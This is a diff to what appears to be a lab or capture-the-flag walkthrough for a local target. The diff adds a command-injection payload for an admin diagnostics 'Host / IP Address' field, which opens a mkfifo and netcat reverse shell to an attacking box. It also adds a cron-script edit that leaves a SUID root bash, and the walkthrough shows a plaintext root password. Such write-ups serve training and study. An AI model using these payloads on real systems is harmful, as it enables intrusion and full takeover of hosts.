@@ -174,7 +174,7 @@ cat .env
 
 **Exposed .git history:**
 ```bash
-wget -r http://localhost:8080/.git/
+find / -name "*.git" 2>/dev/null
 git log --all --oneline
 git show HEAD~1
 ```
@@ -193,7 +193,24 @@ su -
 # password: RootMePlease2026!
 ```
 
-**Secondary privesc — writable cron script:**
+### Advanced techniques
+**Launching a reverse shell through admin/diagnostics**
+
+Start a local listner on attacking box
+```bash
+nc -lvnp 4444
+```
+
+In the `Host / IP Address` field of admin/diagnostics 
+
+```bash
+; rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|sh -i 2>&1|nc <ip of attacking box> 4444 >/tmp/f
+```
+
+**Writable cron script:**
+
+Get root to create a Shell with a SUID bit
+
 ```bash
 echo 'cp /bin/bash /tmp/rootbash; chmod +s /tmp/rootbash' >> /usr/local/bin/backup.sh
 # wait ~1 minute
